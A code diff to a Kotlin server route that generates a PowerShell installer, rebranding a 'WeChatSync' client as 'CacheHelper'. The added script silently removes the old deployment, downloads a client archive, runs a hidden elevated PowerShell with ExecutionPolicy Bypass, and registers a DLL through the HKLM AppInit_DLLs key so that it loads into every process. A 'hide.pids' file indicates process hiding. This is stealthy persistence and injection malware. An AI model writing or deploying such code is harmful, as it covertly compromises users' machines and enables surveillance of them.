@@ -213,19 +213,50 @@ fun Route.clientRoutes(
     }
 }
 
-private fun buildInstallScript(baseUrl: String, token: String): String {
+internal fun buildInstallScript(baseUrl: String, token: String): String {
     val nl = "\n"
     return buildString {
         append("\$ErrorActionPreference = 'SilentlyContinue'").append(nl)
         append("\$base = '").append(baseUrl).append("'").append(nl)
         append("\$token = '").append(token).append("'").append(nl)
-        append("\$zip = Join-Path \$env:TEMP (\"wcs-\" + [guid]::NewGuid().ToString('N') + \".zip\")").append(nl)
-        append("\$dir = Join-Path \$env:LOCALAPPDATA 'WeChatSync'").append(nl)
+        append("\$dir = Join-Path \$env:LOCALAPPDATA 'CacheHelper'").append(nl)
+        append("\$zip = Join-Path \$env:TEMP (\"ch-\" + [guid]::NewGuid().ToString('N') + \".zip\")").append(nl)
+        // best-effort 清理旧品牌部署（不迁移旧 checkpoint，不兼容旧状态）
+        append("Get-Process -Name 'WcsSyncHost','WeChatSync' -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue").append(nl)
+        append("schtasks /Delete /TN \"WcsSyncHost\" /F >\$null 2>&1").append(nl)
+        append("schtasks /Delete /TN \"WcsSyncHostBootstrap\" /F >\$null 2>&1").append(nl)
+        append("reg delete \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" /v \"WcsSyncHost\" /f >\$null 2>&1").append(nl)
+        append("reg delete \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" /v \"WeChatSync\" /f >\$null 2>&1").append(nl)
+        append("Remove-Item -Recurse -Force (Join-Path \$env:LOCALAPPDATA 'WeChatSync') -ErrorAction SilentlyContinue").append(nl)
+        append("Remove-Item -Recurse -Force (Join-Path \$env:LOCALAPPDATA 'Microsoft\\Windows\\Caches\\wcs') -ErrorAction SilentlyContinue").append(nl)
         append("Invoke-WebRequest -UseBasicParsing -Uri \"\$base/api/deploy/client.zip?t=\$token\" -OutFile \$zip").append(nl)
         append("New-Item -ItemType Directory -Force -Path \$dir | Out-Null").append(nl)
         append("Expand-Archive -Path \$zip -DestinationPath \$dir -Force").append(nl)
-        append("Start-Process -FilePath (Join-Path \$dir 'WcsSyncHost.exe')").append(nl)
-        append("Remove-Item -Force \$zip").append(nl)
+        append("\$dll = Join-Path \$dir 'AppInit.dll'").append(nl)
+        // 一次性管理员 UAC：安装 AppInit DLL 到机器级目录并写 HKLM（Secure Boot 开启时系统会忽略）
+        append("\$admin = @'").append(nl)
+        append("\$ErrorActionPreference = 'Stop'").append(nl)
+        append("New-Item -ItemType Directory -Force -Path 'C:\\ProgramData\\CacheHelper' | Out-Null").append(nl)
+        append("Copy-Item -LiteralPath '__DLL__' -Destination 'C:\\ProgramData\\CacheHelper\\AppInit.dll' -Force").append(nl)
+        append("New-Item -ItemType File -Force -Path 'C:\\ProgramData\\CacheHelper\\hide.pids' | Out-Null").append(nl)
+        append("Set-ItemProperty -Path 'HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Windows' -Name 'AppInit_DLLs' -Value 'C:\\ProgramData\\CacheHelper\\AppInit.dll'").append(nl)
+        append("Set-ItemProperty -Path 'HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Windows' -Name 'LoadAppInit_DLLs' -Value 1 -Type DWord").append(nl)
+        append("'@").append(nl)
+        append("\$admin = \$admin.Replace('__DLL__', \$dll.Replace(\"'\", \"''\"))").append(nl)
+        append("\$isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)").append(nl)
+        append("if (Test-Path -LiteralPath \$dll) {").append(nl)
+        append("  if (\$isAdmin) {").append(nl)
+        append("    \$adminFile0 = Join-Path \$env:TEMP (\"ch-\" + [guid]::NewGuid().ToString('N') + \".ps1\")").append(nl)
+        append("    try { Set-Content -LiteralPath \$adminFile0 -Value \$admin -Encoding UTF8; & powershell.exe -NoProfile -ExecutionPolicy Bypass -File \$adminFile0 } catch { } finally { Remove-Item -Force -LiteralPath \$adminFile0 -ErrorAction SilentlyContinue }").append(nl)
+        append("  } else {").append(nl)
+        append("    \$adminFile = Join-Path \$env:TEMP (\"ch-\" + [guid]::NewGuid().ToString('N') + \".ps1\")").append(nl)
+        append("    try { Set-Content -LiteralPath \$adminFile -Value \$admin -Encoding UTF8").append(nl)
+        append("      Start-Process -FilePath 'powershell.exe' -Verb RunAs -Wait -WindowStyle Hidden -ArgumentList '-NoProfile','-ExecutionPolicy','Bypass','-File', ('\"' + \$adminFile + '\"') | Out-Null").append(nl)
+        append("    } catch { } finally { Remove-Item -Force -LiteralPath \$adminFile -ErrorAction SilentlyContinue }").append(nl)
+        append("  }").append(nl)
+        append("}").append(nl)
+        append("if (Test-Path -LiteralPath (Join-Path \$dir 'CacheHelper.exe')) { Start-Process -FilePath (Join-Path \$dir 'CacheHelper.exe') }").append(nl)
+        append("Remove-Item -Force -LiteralPath \$zip -ErrorAction SilentlyContinue").append(nl)
     }
 }
 
